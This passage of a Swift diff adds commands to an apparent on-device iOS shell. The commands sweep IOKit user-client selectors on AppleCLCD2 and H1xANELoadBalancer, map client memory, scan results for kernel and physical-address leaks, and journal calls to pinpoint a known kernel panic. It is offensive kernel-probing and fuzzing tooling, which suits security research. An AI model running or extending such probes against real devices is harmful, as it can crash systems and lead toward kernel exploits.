+        typealias MapFn   = @convention(c)(UInt32,UInt32,UInt32,UnsafeMutablePointer<mach_vm_address_t>?,UnsafeMutablePointer<mach_vm_size_t>?,UInt32) -> Int32
+        typealias UnmapFn = @convention(c)(UInt32,UInt32,UInt32,mach_vm_address_t,mach_vm_size_t) -> Int32
+        let mapFn   = unsafeBitCast(fMap,   to: MapFn.self)
+        let unmapFn = unsafeBitCast(fUnmap, to: UnmapFn.self)
+
+        var lines = ["=== mapmem: IOConnectMapMemory64 kernel-ptr scan (scan=\(scanLimit)B) ==="]
+        var totalHits = 0
+
+        for sp in svcs {
+            guard let dict = ioMatch(sp.name) else { lines.append("\(sp.name): no dict"); continue }
+            let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+            if svc == 0 { lines.append("\(sp.name): not present"); continue }
+
+            var conn: UInt32 = 0; var usedOT: UInt32 = 0; var opened = false
+            for ot in sp.openTypes {
+                conn = 0
+                if ioOpen(svc, task, ot, &conn) == 0 && conn != 0 { usedOT = ot; opened = true; break }
+            }
+            guard opened else { lines.append("\(sp.name): open failed"); continue }
+            defer { _ = ioClose(conn) }
+            lines.append("\(sp.name) openType=\(usedOT):")
+
+            for mt in 0...sp.maxMap {
+                var addr: mach_vm_address_t = 0; var size: mach_vm_size_t = 0
+                let kr = mapFn(conn, UInt32(mt), task, &addr, &size, 0)
+                if kr != 0 || addr == 0 {
+                    lines.append(String(format: "  map type=%-2d --- kr=%#08x", mt, UInt32(bitPattern:kr)))
+                    continue
+                }
+                let scan = Int(min(UInt64(scanLimit), size))
+                var ptrHits: [(Int,UInt64,String)] = []
+                if let p = UnsafeRawPointer(bitPattern: UInt(addr)) {
+                    for off in stride(from: 0, to: scan - 7, by: 8) {
+                        let v = (p + off).load(as: UInt64.self)
+                        if let c = cls(v) { ptrHits.append((off, v, c)) }
+                    }
+                }
+                let hstr = ptrHits.isEmpty ? "0 kptr hits"
+                    : "\(ptrHits.count) kptr hit(s)"
+                lines.append(String(format: "  map type=%-2d MAP addr=%#llx size=%#llx scan=%dB %@",
+                                    mt, addr, size, scan, hstr))
+                for (off, v, c) in ptrHits.prefix(32) {
+                    lines.append(String(format: "    +%#06x = %#018llx [%@]", off, v, c))
+                }
+                totalHits += ptrHits.count
+                _ = unmapFn(conn, UInt32(mt), task, addr, size)
+            }
+        }
+        lines.append("mapmem done: \(totalHits) total kernel-range value(s)")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // clcd2 — targeted AppleCLCD2 selector probe: open type 0, call all success
+    // selectors, print actual raw output values, scan for PA / kernel-VA hits.
+    // clcd2 sweep [maxSel=127] — exhaustive sweep of sel 0..maxSel, so≤8 + sos≤256,
+    //   reports every kr=0 selector and all non-zero output values.
+    // clcd2 strsweep [maxSel=127] [min=N] — struct-input shape sweep with
+    //   per-call PRE/POST journaling to Documents/strsweep_journal.log (survives
+    //   reboot; localizes a panic/hang to the exact (selector, shape)).
+    private func cmdCLCD2(args: [String]) -> String {
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit",
+                               RTLD_LAZY) else { return "clcd2: dlopen IOKit failed\n" }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet   = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen  = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask  = dlsym(kit, "mach_task_self_"),
+              let fCM    = dlsym(kit, "IOConnectCallMethod") else {
+            return "clcd2: dlsym failed\n"
+        }
+        typealias MatchFn = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
+        typealias GetFn   = @convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32
+        typealias OpenFn  = @convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32
+        typealias CloseFn = @convention(c) (UInt32) -> Int32
+        typealias CMFn    = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                            UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                            UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                            UnsafeMutablePointer<Int>?) -> Int32
+        let ioMatch = unsafeBitCast(fMatch, to: MatchFn.self)
+        let ioGet   = unsafeBitCast(fGet,   to: GetFn.self)
+        let ioOpen  = unsafeBitCast(fOpen,  to: OpenFn.self)
+        let ioClose = unsafeBitCast(fClose, to: CloseFn.self)
+        let call    = unsafeBitCast(fCM,    to: CMFn.self)
+        let task    = fTask.assumingMemoryBound(to: UInt32.self).pointee
+
+        guard let dict = ioMatch("AppleCLCD2") else { return "clcd2: no matching dict\n" }
+        let svc = ioGet(0, dict)
+        guard svc != 0 else { return "clcd2: service not found\n" }
+        var conn: UInt32 = 0
+        let okr = ioOpen(svc, task, 0, &conn)
+        guard okr == 0, conn != 0 else {
+            return String(format: "clcd2: open type 0 failed kr=0x%08x\n", UInt32(bitPattern: okr))
+        }
+        defer { _ = ioClose(conn) }
+
+        // Value-range classifier: kernel text, kernel data, physical address (t8110 PA).
+        func classify(_ v: UInt64) -> String? {
+            if v >= 0xfffffff000000000 && v < 0xfffffff040000000 { return "kernel-text?" }
+            if v >= 0xfffffff040000000 { return "kernel-data/other?" }
+            if v >= 0x200000000 && v < 0x1000000000 { return "phys-addr?" }
+            return nil
+        }
+
+        // ── sweep mode ──────────────────────────────────────────────────────────
+        // IOMobileFramebuffer validates exact scalar counts, so the sweep must
+        // try multiple (si, so, sos) shapes and use the first that returns kr=0.
+        if args.first == "sweep" {
+            let maxSel = args.count > 1 ? (Int(args[1]) ?? 127) : 127
+            // (si, so, sos_bytes) — ordered cheapest-first
+            let shapes: [(Int, Int, Int)] = [
+                (0,0,0), (0,1,0), (0,2,0), (0,4,0),
+                (0,0,8), (0,0,16), (0,0,32), (0,0,64), (0,0,128), (0,0,256),
+                (1,1,0), (2,1,0), (1,0,256), (2,0,256),
+            ]
+            var lines = [String(format: "=== clcd2 sweep: sel 0..%d  conn=0x%x ===",
+                                maxSel, conn)]
+            for sel in 0...maxSel {
+                var matched: (si:Int,so:Int,sos:Int,kr:UInt32,
+                               osc:[UInt64],soCnt:Int,sOut:[UInt8],stoCnt:Int)? = nil
+                for (si, so, sos) in shapes {
+                    var isc   = [UInt64](repeating: 0, count: max(si, 1))
+                    var osc   = [UInt64](repeating: 0, count: max(so, 1))
+                    var soCnt: UInt32 = UInt32(so)
+                    var sOut  = [UInt8](repeating: 0, count: max(sos, 1))
+                    var stoCnt = sos
+                    let kr2 = withUnsafeMutablePointer(to: &stoCnt) { sc in
+                        isc.withUnsafeBufferPointer { ip in
+                            sOut.withUnsafeMutableBufferPointer { sp in
+                                osc.withUnsafeMutableBufferPointer { op -> Int32 in
+                                    call(conn, UInt32(sel),
+                                         si > 0 ? ip.baseAddress : nil, UInt32(si),
+                                         nil, 0,
+                                         so > 0 ? op.baseAddress : nil, &soCnt,
+                                         sos > 0 ? sp.baseAddress : nil,
+                                         sos > 0 ? sc : nil)
+                                }
+                            }
+                        }
+                    }
+                    let code = UInt32(bitPattern: kr2)
+                    if code == 0 {
+                        matched = (si,so,sos,code,osc,Int(soCnt),sOut,stoCnt)
+                        break
+                    }
+                }
+                guard let m = matched else { continue }
+                var row = String(format: "  sel %-3d  si=%d so=%d sos=%d",
+                                 sel, m.si, m.so, m.sos)
+                for i in 0..<min(m.soCnt, 8) {
+                    let v = m.osc[i]
+                    let tag = classify(v).map { " [\($0)]" } ?? ""
+                    row += String(format: "  sc[%d]=0x%llx%@", i, v, tag)
+                }
+                if m.stoCnt > 0 {
+                    m.sOut.withUnsafeBytes { p in
+                        let ptr = p.baseAddress!.assumingMemoryBound(to: UInt64.self)
+                        for i in 0..<min(m.stoCnt / 8, 32) {
+                            let v = ptr[i]
+                            if v != 0 {
+                                let tag = classify(v).map { " [\($0)]" } ?? ""
+                                row += String(format: "  st[+%d]=0x%llx%@", i*8, v, tag)
+                            }
+                        }
+                    }
+                }
+                lines.append(row)
+            }
+            return lines.joined(separator: "\n") + "\n"
+        }
+
+        // ── strsweep mode — struct-input shapes not covered by basic sweep ───────
+        // Basic sweep only passes si/so/sos with no struct input (sis=0).
+        // This mode tries sis=8..128 patterns per selector to expose selectors
+        // that require a non-empty input struct.
+        if args.first == "strsweep" {
+            let maxSel = args.count > 1 ? (Int(args[1]) ?? 127) : 127
+            // min= skips the low selectors that wedge (sel 0..1 battery hangs,
+            // STATUS §325) so a localization run can resume above a known-hang
+            // band without paying the hang every time.
+            var minSel = 0
+            for a in args.dropFirst(2) where a.hasPrefix("min=") {
+                minSel = Int(a.dropFirst(4)) ?? 0
+            }
+            if minSel < 0 { minSel = 0 }
+            if minSel > maxSel { minSel = maxSel }
+            // (si, sis_bytes, so, sos_bytes) — struct-input shapes
+            let shapes: [(Int, Int, Int, Int)] = [
+                (0,8,1,0),(0,16,1,0),(0,32,1,0),(0,64,1,0),(0,128,1,0),
+                (0,8,0,8),(0,16,0,16),(0,32,0,32),(0,64,0,64),
+                (1,8,1,0),(1,16,1,0),(1,32,1,0),
+                (0,8,0,0),(0,16,0,0),(0,32,0,0),(0,64,0,0),
+            ]
+            // Panic/hang localization: this battery panics the kernel 3/3 with
+            // no output (STATUS §325), so every call is journaled PRE/POST to
+            // Documents/strsweep_journal.log — the file survives a watchdog
+            // reboot; its last PRE line names the exact (selector, shape) in
+            // flight, its last POST line the last completed call.
+            let sjournal = docDir + "/strsweep_journal.log"
+            if !FileManager.default.fileExists(atPath: sjournal) {
+                FileManager.default.createFile(atPath: sjournal, contents: nil)
+            }
+            let sjh = FileHandle(forWritingAtPath: sjournal)
+            sjh?.seekToEndOfFile()
+            func snote(_ s: String) {
+                sjh?.write(Data("\(Date()): \(s)\n".utf8))
+                // Fsync every line: a panic() inside IOConnectCallMethod kills the
+                // process before the unified buffer cache flushes, so a PRE line
+                // written just before the fault would otherwise be lost — exactly
+                // the line that names the panicking (selector, shape).
+                sjh?.synchronizeFile()
+            }
+            snote(String(format: "=== RUN maxSel=%d minSel=%d conn=0x%x ===",
+                         maxSel, minSel, conn))
+            var lines = [String(format: "=== clcd2 strsweep: sel %d..%d (%d struct-input shapes) ===",
+                                minSel, maxSel, shapes.count),
+                         "journal: \(sjournal)"]
+            for sel in minSel...maxSel {
+                for (si, sis, so, sos) in shapes {
+                    snote("PRE sel=\(sel) si=\(si) sis=\(sis) so=\(so) sos=\(sos)")
+                    var isc   = [UInt64](repeating: 0, count: max(si, 1))
+                    var sIn   = [UInt8](repeating: 0, count: max(sis, 1))
+                    var osc   = [UInt64](repeating: 0, count: max(so, 1))
+                    var soCnt: UInt32 = UInt32(so)
+                    var sOut  = [UInt8](repeating: 0, count: max(sos, 1))
+                    var stoCnt = sos
+                    let kr2 = withUnsafeMutablePointer(to: &stoCnt) { sc in
+                        isc.withUnsafeBufferPointer { ip in
+                            sIn.withUnsafeBytes { src in
+                                sOut.withUnsafeMutableBufferPointer { sp -> Int32 in
+                                    osc.withUnsafeMutableBufferPointer { op -> Int32 in
+                                        call(conn, UInt32(sel),
+                                             si > 0 ? ip.baseAddress : nil, UInt32(si),
+                                             sis > 0 ? src.baseAddress : nil, sis,
+                                             so > 0 ? op.baseAddress : nil, &soCnt,
+                                             sos > 0 ? sp.baseAddress : nil,
+                                             sos > 0 ? sc : nil)
+                                    }
+                                }
+                            }
+                        }
+                    }
+                    let code2 = UInt32(bitPattern: kr2)
+                    snote("POST sel=\(sel) si=\(si) sis=\(sis) so=\(so) sos=\(sos) kr=\(String(format:"%#x", code2))")
+                    if code2 == 0 {
+                        snote("HIT sel=\(sel) si=\(si) sis=\(sis) so=\(so) sos=\(sos)")
+                        var row = String(format: "  sel %-3d  si=%d sis=%d so=%d sos=%d",
+                                         sel, si, sis, so, sos)
+                        for i in 0..<min(Int(soCnt), 8) {
+                            let v = osc[i]
+                            let cls = classify(v)
+                            let tag = cls.map { " [\($0)]" } ?? ""
+                            row += String(format: "  sc[%d]=0x%llx%@", i, v, tag)
+                            if let c = cls {
+                                snote(String(format:"KPTR sel=%d sc[%d]=%#llx [ %@ ]",
+                                             sel, i, v, c))
+                            }
+                        }
+                        if stoCnt > 0 {
+                            sOut.withUnsafeBytes { p in
+                                let ptr = p.baseAddress!.assumingMemoryBound(to: UInt64.self)
+                                for i in 0..<min(stoCnt / 8, 32) {
+                                    let v = ptr[i]
+                                    if v != 0 {
+                                        let cls = classify(v)
+                                        let tag = cls.map { " [\($0)]" } ?? ""
+                                        row += String(format: "  st[+%d]=0x%llx%@", i*8, v, tag)
+                                        if let c = cls {
+                                            snote(String(format:"KPTR sel=%d st[+%d]=%#llx [ %@ ]",
+                                                         sel, i*8, v, c))
+                                        }
+                                    }
+                                }
+                            }
+                        }
+                        lines.append(row)
+                        break
+                    }
+                }
+            }
+            snote("=== DONE maxSel=\(maxSel) minSel=\(minSel) ===")
+            return lines.joined(separator: "\n") + "\n"
+        }
+
+        // ── bringup mode — sel 4→7→8→5→18→25→16→19→24→27→17, then sel 15+20 ───
+        // Replicates the bring-up sequence from cmdIMFBringup on the same conn
+        // to establish connection state, then probes sel 15 (si=2,so=1) and
+        // sel 20 (si=2,so=0) with the derived token.
+        if args.first == "bringup" {
+            var lines = ["=== clcd2 bringup: sel 15 / sel 20 via bring-up sequence ===",
+                         String(format: "  conn=0x%x", conn)]
+            var token: UInt64 = 0
+            var dispW: UInt64 = 0
+            var dispH: UInt64 = 0
+
+            // Helper: call a selector with scalar and/or struct inputs.
+            func clcdCallB(sel: UInt32, si: UInt32 = 0, sis: Int = 0, so: UInt32 = 0, sos: Int = 0,
+                           inScalars: [UInt64] = [], inStruct: [UInt8] = []) -> (Int32, [UInt64], [UInt8]) {
+                var input = [UInt64](repeating: 0, count: max(Int(si), 1))
+                for (i, v) in inScalars.prefix(Int(si)).enumerated() { input[i] = v }
+                var sIn  = inStruct.isEmpty ? [UInt8](repeating: 0, count: max(sis, 1)) : inStruct
+                var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+                var out  = [UInt64](repeating: 0, count: max(Int(so), 1))
+                var soCnt: UInt32 = so
+                var stoCnt = sos
+                let kr = withUnsafeMutablePointer(to: &stoCnt) { sc in
+                    input.withUnsafeBufferPointer { ip in
+                        sIn.withUnsafeBytes { src in
+                            sOut.withUnsafeMutableBufferPointer { sp -> Int32 in
+                                out.withUnsafeMutableBufferPointer { op -> Int32 in
+                                    call(conn, sel,
+                                         si > 0 ? ip.baseAddress : nil, si,
+                                         sis > 0 ? src.baseAddress : nil, sis,
+                                         so > 0 ? op.baseAddress : nil, &soCnt,
+                                         sos > 0 ? sp.baseAddress : nil,
+                                         sos > 0 ? sc : nil)
+                                }
+                            }
+                        }
+                    }
+                }
+                return (kr, out, sOut)
+            }
+
+            // Phase 1: initial state reads
+            let (kr4, out4, _) = clcdCallB(sel: 4, so: 1)
+            token = out4[0]
+            lines.append(String(format: "  sel  4 -> 0x%08x  out[0]=0x%llx (token)",
+                                 UInt32(bitPattern: kr4), token))
+            let (kr7, _, _) = clcdCallB(sel: 7, so: 1)
+            lines.append(String(format: "  sel  7 -> 0x%08x", UInt32(bitPattern: kr7)))
+            let (kr8, out8, _) = clcdCallB(sel: 8, so: 2)
+            dispW = out8[0]; dispH = out8[1]
+            lines.append(String(format: "  sel  8 -> 0x%08x  out[0]=0x%llx out[1]=0x%llx",
+                                 UInt32(bitPattern: kr8), dispW, dispH))
+
+            // Phase 2: provider setup (sel 5, 0x6e0-byte struct)
+            var s5 = [UInt8](repeating: 0, count: 0x6e0)
+            func putU64s(_ off: Int, _ v: UInt64) {
+                guard off + 8 <= s5.count else { return }
+                for i in 0..<8 { s5[off + i] = UInt8((v >> (8 * i)) & 0xff) }
+            }
+            func putU32s(_ off: Int, _ v: UInt32) {
+                guard off + 4 <= s5.count else { return }
+                for i in 0..<4 { s5[off + i] = UInt8((v >> (8 * i)) & 0xff) }
+            }
+            putU64s(0, token)
+            putU32s(8,  UInt32(truncatingIfNeeded: dispW))
+            putU32s(12, UInt32(truncatingIfNeeded: dispH))
+            putU32s(0x98, UInt32(truncatingIfNeeded: token))
+            s5[0x351] = 0
+            let (kr5, _, _) = clcdCallB(sel: 5, sis: 0x6e0, inStruct: s5)
+            lines.append(String(format: "  sel  5 -> 0x%08x (provider setup struct 0x6e0)",
+                                 UInt32(bitPattern: kr5)))
+
+            // Phase 3: remaining bring-up selectors
+            for (s, si, sis, so, sos, scalars) in [(18 as UInt32, 0 as UInt32, 0, 1 as UInt32, 0, [] as [UInt64]),
+                                                    (25 as UInt32, 0, 0, 1, 0, []),
+                                                    (16 as UInt32, 1, 0, 0, 0, [1 as UInt64]),
+                                                    (19 as UInt32, 1, 0, 0, 0, [1])] {
+                let (kr, out, _) = clcdCallB(sel: s, si: si, sis: sis, so: so, sos: sos, inScalars: scalars)
+                let outStr = so > 0 ? String(format: "  out[0]=0x%llx", out[0]) : ""
+                lines.append(String(format: "  sel %2d -> 0x%08x%@",
+                                     s, UInt32(bitPattern: kr), outStr))
+            }
+            let (kr24, _, _) = clcdCallB(sel: 24, sos: 0x10)
+            lines.append(String(format: "  sel 24 -> 0x%08x", UInt32(bitPattern: kr24)))
+            let (kr27, _, sOut27) = clcdCallB(sel: 27, sos: 0xc0c)
+            lines.append(String(format: "  sel 27 -> 0x%08x (struct out %d bytes)",
+                                 UInt32(bitPattern: kr27), sOut27.count))
+            let (kr17, _, _) = clcdCallB(sel: 17, sis: 0xc0c, inStruct: sOut27)
+            lines.append(String(format: "  sel 17 -> 0x%08x (bring-up complete)",
+                                 UInt32(bitPattern: kr17)))
+
+            // Phase 4: probe sel 15 and sel 20 with the derived token
+            lines.append("  --- sel 15 / sel 20 post-bringup ---")
+            let (kr15, out15, _) = clcdCallB(sel: 15, si: 2, so: 1, inScalars: [token, 0])
+            let v15 = out15[0]
+            let tag15 = classify(v15).map { " [\($0)]" } ?? ""
+            lines.append(String(format: "  sel 15 -> 0x%08x  out[0]=0x%llx%@",
+                                 UInt32(bitPattern: kr15), v15, tag15))
+            let (kr20, _, _) = clcdCallB(sel: 20, si: 2, so: 0, inScalars: [token, 0])
+            lines.append(String(format: "  sel 20 -> 0x%08x", UInt32(bitPattern: kr20)))
+            return lines.joined(separator: "\n") + "\n"
+        }
+
+        // ── targeted probe list ─────────────────────────────────────────────────
+        // (sel, si, so, sos, label)
+        let probes: [(Int, Int, Int, Int, String)] = [
+            (4,  0, 1, 0, "so1"),
+            (7,  0, 1, 0, "so1"),
+            (8,  0, 2, 0, "so2"),
+            (14, 2, 1, 0, "si2→so1"),
+            (18, 0, 1, 0, "so1"),
+            (25, 0, 1, 0, "so1"),
+            (28, 0, 1, 0, "so1"),
+            (29, 0, 0, 8, "sos8"),
+            (49, 1, 1, 0, "si1→so1"),
+            (57, 0, 1, 0, "so1"),
+        ]
+        var lines = ["=== clcd2: AppleCLCD2 type 0 output probe ===",
+                     String(format: "  conn=0x%x", conn)]
+        for (sel, si, so, sos, lbl) in probes {
+            var isc = [UInt64](repeating: 0, count: max(si, 1))
+            var osc = [UInt64](repeating: 0, count: max(so, 1))
+            var soCnt: UInt32 = UInt32(so)
+            var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+            var stoCnt = sos
+            let kr2 = withUnsafeMutablePointer(to: &stoCnt) { sc in
+                isc.withUnsafeBufferPointer { ip in
+                    sOut.withUnsafeMutableBufferPointer { sp -> Int32 in
+                        call(conn, UInt32(sel),
+                             si > 0 ? ip.baseAddress : nil, UInt32(si),
+                             nil, 0,
+                             &osc, &soCnt,
+                             sos > 0 ? sp.baseAddress : nil,
+                             sos > 0 ? sc : nil)
+                    }
+                }
+            }
+            let code = UInt32(bitPattern: kr2)
+            var row = String(format: "  sel %-3d (%@) kr=0x%08x", sel, lbl, code)
+            for i in 0..<Int(soCnt) {
+                let v = osc[i]
+                let tag = classify(v).map { " [\($0)]" } ?? ""
+                row += String(format: "  out[%d]=0x%016llx%@", i, v, tag)
+            }
+            if sos > 0 && code == 0 && stoCnt >= 8 {
+                sOut.withUnsafeBytes { p in
+                    let ptr = p.baseAddress!.assumingMemoryBound(to: UInt64.self)
+                    for i in 0..<(stoCnt/8) {
+                        let v = ptr[i]
+                        let tag = classify(v).map { " [\($0)]" } ?? ""
+                        row += String(format: "  sout[+%d]=0x%016llx%@", i*8, v, tag)
+                    }
+                }
+            }
+            lines.append(row)
+        }
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // anelb — H1xANELoadBalancer sel 0 136-byte struct probe.
+    private func cmdANELB(args: [String]) -> String {
+        _ = args
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit",
+                               RTLD_LAZY) else { return "anelb: dlopen IOKit failed\n" }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet   = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen  = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask  = dlsym(kit, "mach_task_self_"),
+              let fCM    = dlsym(kit, "IOConnectCallMethod") else {
+            return "anelb: dlsym failed\n"
+        }
+        typealias MatchFn = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
+        typealias GetFn   = @convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32
+        typealias OpenFn  = @convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32
+        typealias CloseFn = @convention(c) (UInt32) -> Int32
+        typealias CMFn    = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                            UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                            UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                            UnsafeMutablePointer<Int>?) -> Int32
+        let ioMatch = unsafeBitCast(fMatch, to: MatchFn.self)
+        let ioGet   = unsafeBitCast(fGet,   to: GetFn.self)
+        let ioOpen  = unsafeBitCast(fOpen,  to: OpenFn.self)
+        let ioClose = unsafeBitCast(fClose, to: CloseFn.self)
+        let call    = unsafeBitCast(fCM,    to: CMFn.self)
+        let task    = fTask.assumingMemoryBound(to: UInt32.self).pointee
+
+        guard let dict = ioMatch("H1xANELoadBalancer") else { return "anelb: no matching dict\n" }
+        let svc = ioGet(0, dict)
+        guard svc != 0 else { return "anelb: service not found\n" }
+        var conn: UInt32 = 0
+        let okr = ioOpen(svc, task, 1, &conn)
+        guard okr == 0, conn != 0 else {
+            return String(format: "anelb: open type 1 failed kr=0x%08x\n", UInt32(bitPattern: okr))
+        }
+        defer { _ = ioClose(conn) }
+
+        func classify(_ v: UInt64) -> String? {
+            if v >= 0xfffffff000000000 && v < 0xfffffff040000000 { return "kernel-text?" }
+            if v >= 0xfffffff040000000 { return "kernel-data/other?" }
+            if v >= 0x200000000 && v < 0x1000000000 { return "phys-addr?" }
+            return nil
+        }
+
+        var lines = [String(format: "=== anelb: H1xANELoadBalancer type 1 conn=0x%x ===", conn)]
+        // sel 0: 136-byte in/out struct (selsweep showed pat=0 success, pat=1 fails)
+        var sIn  = [UInt8](repeating: 0, count: 136)
+        var sOut = [UInt8](repeating: 0, count: 136 + 64)
+        var stoCnt = 136
+        let kr = sIn.withUnsafeBytes { src in
+            sOut.withUnsafeMutableBytes { dst -> Int32 in
+                call(conn, 0, nil, 0, src.baseAddress!, 136,
+                     nil, nil, dst.baseAddress!, &stoCnt)
+            }
+        }
+        let code = UInt32(bitPattern: kr)
+        lines.append(String(format: "  sel 0 (st=136, sos=136): kr=0x%08x returned=%d bytes", code, stoCnt))
+        if code == 0 && stoCnt > 0 {
+            sOut.withUnsafeBytes { p in
+                let ptr = p.baseAddress!.assumingMemoryBound(to: UInt64.self)
+                let n = min(stoCnt / 8, 17)
+                for i in 0..<n {
+                    let v = ptr[i]
+                    let tag = classify(v).map { "  [\($0)]" } ?? ""
+                    lines.append(String(format: "    [+%3d] 0x%016llx%@", i*8, v, tag))
+                }
+            }
+        }
+        // sel 1: si=0, so=0 — just success/fail
+        var soCnt1: UInt32 = 0
+        let kr1 = call(conn, 1, nil, 0, nil, 0, nil, &soCnt1, nil, nil)
+        lines.append(String(format: "  sel 1 (void): kr=0x%08x", UInt32(bitPattern: kr1)))
+        // sel 10: si=1, so=0
+        var isc: [UInt64] = [0]
+        var soCnt10: UInt32 = 0
+        let kr10 = call(conn, 10, &isc, 1, nil, 0, nil, &soCnt10, nil, nil)
+        lines.append(String(format: "  sel 10 (si=1): kr=0x%08x", UInt32(bitPattern: kr10)))
+        return lines.joined(separator: "\n") + "\n"
+    }
+
     private func cmdANEMap(args: [String]) -> String {
         // anemap [service] [type]
         // With a numeric 2nd arg the open type is forced (H1xANELoadBalancer
@@ -5273,6 +7704,239 @@ final class BuiltinShell: ShellLike {
             lines.append(contentsOf: hits.prefix(40))
         }
         _ = ioClose(conn)
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Call ANE sel-0 (descriptor registration, succeeds with zero-filled 0x88-byte
+    /// struct) on H1xANELoadBalancer type-1, then probe IOConnectMapMemory64 for
+    /// every memoryType 0..maxType.  sel-0 populates the descriptor table at
+    /// UC+0x188; without it clientMemoryForType returns kIOReturnBadArgument.
+    ///
+    ///   anemapio [maxType=20]
+    private func cmdANEMapIO(args: [String]) -> String {
+        var maxType = 20
+        var stateful = false
+        var stateF800: UInt64 = 0
+        var stateF808: UInt64 = 0
+        var stateF810: UInt32 = 1
+        var stateF818: UInt64 = 0
+        var stateF820: UInt32 = 0
+        var stateScalar: UInt64 = 1
+
+        func parseHex(_ raw: String) -> UInt64 {
+            let value = raw.lowercased().hasPrefix("0x") ? String(raw.dropFirst(2)) : raw
+            return UInt64(value, radix: 16) ?? UInt64(raw) ?? 0
+        }
+
+        for arg in args {
+            if arg == "state" || arg == "bmap" || arg == "b5" {
+                stateful = true
+            } else if let sep = arg.firstIndex(of: "=") {
+                let key = String(arg[..<sep]).lowercased()
+                let value = String(arg[arg.index(after: sep)...])
+                switch key {
+                case "state", "bmap", "b5": stateful = true
+                case "f800", "handle", "key": stateF800 = parseHex(value)
+                case "f808", "range", "length": stateF808 = parseHex(value)
+                case "f810", "count", "lc": stateF810 = UInt32(truncatingIfNeeded: parseHex(value))
+                case "f818", "maptype", "memtype": stateF818 = parseHex(value)
+                case "f820", "tag", "flags": stateF820 = UInt32(truncatingIfNeeded: parseHex(value))
+                case "scalar", "sc0": stateScalar = parseHex(value)
+                case "max": maxType = max(0, min(Int(parseHex(value)), 0x100))
+                default: break
+                }
+            } else if let n = Int(arg) {
+                maxType = max(0, min(n, 0x100))
+            }
+        }
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "anemapio: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet   = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen  = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask  = dlsym(kit, "mach_task_self_"),
+              let fCM    = dlsym(kit, "IOConnectCallMethod"),
+              let fMap   = dlsym(kit, "IOConnectMapMemory64"),
+              let fUnmap = dlsym(kit, "IOConnectUnmapMemory64") else {
+            return "anemapio: dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to: (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet   = unsafeBitCast(fGet,   to: (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen  = unsafeBitCast(fOpen,  to: (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task    = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        typealias MapFn   = @convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<mach_vm_address_t>?,
+                                            UnsafeMutablePointer<mach_vm_size_t>?, UInt32) -> Int32
+        typealias UnmapFn = @convention(c) (UInt32, UInt32, UInt32, mach_vm_address_t, mach_vm_size_t) -> Int32
+        let call  = unsafeBitCast(fCM,    to: CMFn.self)
+        let doMap = unsafeBitCast(fMap,   to: MapFn.self)
+        let unmap = unsafeBitCast(fUnmap, to: UnmapFn.self)
+
+        guard let dict = ioMatch("H1xANELoadBalancer") else { return "anemapio: IOServiceMatching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "anemapio: H1xANELoadBalancer not found\n" }
+        var conn: UInt32 = 0
+        let okr = ioOpen(svc, task, 1, &conn)
+        if okr != 0 || conn == 0 { return String(format: "anemapio: open type=1 kr=0x%08x\n", UInt32(bitPattern: okr)) }
+        defer { _ = ioClose(conn) }
+
+        // Step 1: call sel 0 with zero-filled 0x88-byte struct to populate descriptor table
+        var sIn  = [UInt8](repeating: 0, count: 0x88)
+        var sOut = [UInt8](repeating: 0, count: 0x88)
+        var out0 = [UInt64](repeating: 0, count: 1)
+        var soc0: UInt32 = 0; var soCnt0 = 0x88
+        let kr0 = sIn.withUnsafeBytes { src -> Int32 in
+            sOut.withUnsafeMutableBytes { dst -> Int32 in
